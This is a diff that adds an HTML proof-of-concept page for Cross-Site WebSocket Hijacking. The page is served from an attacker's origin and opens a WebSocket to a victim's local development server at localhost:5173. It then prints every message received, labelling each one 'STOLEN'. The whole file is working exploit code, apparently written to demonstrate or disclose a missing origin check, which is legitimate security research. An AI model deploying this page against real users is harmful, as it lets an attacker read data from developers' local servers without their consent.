@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h1>Cross-Site WebSocket Hijacking PoC</h1>
+<p><b>Attacker origin:</b> <script>document.write(window.location.origin)</script></p>
+<p><b>Target:</b> ws://localhost:5173/ (victim's local dev server)</p>
+<hr>
+<pre id="output">Attacking...</pre>
+<script>
+const out = document.getElementById("output");
+
+try {
+  const ws = new WebSocket("ws://localhost:5173/");
+  ws.onopen = () => {
+    out.textContent += "\n[WS] CONNECTED to victim's dev server from " + window.location.origin;
+  };
+  ws.onmessage = (e) => {
+    out.textContent += "\n[WS] STOLEN: " + e.data;
+  };
+  ws.onerror = () => {
+    out.textContent += "\n[WS] Failed";
+  };
+} catch(e) {
+  out.textContent += "\n[WS] Error: " + e;
+}
+</script>
+</body>
+</html>
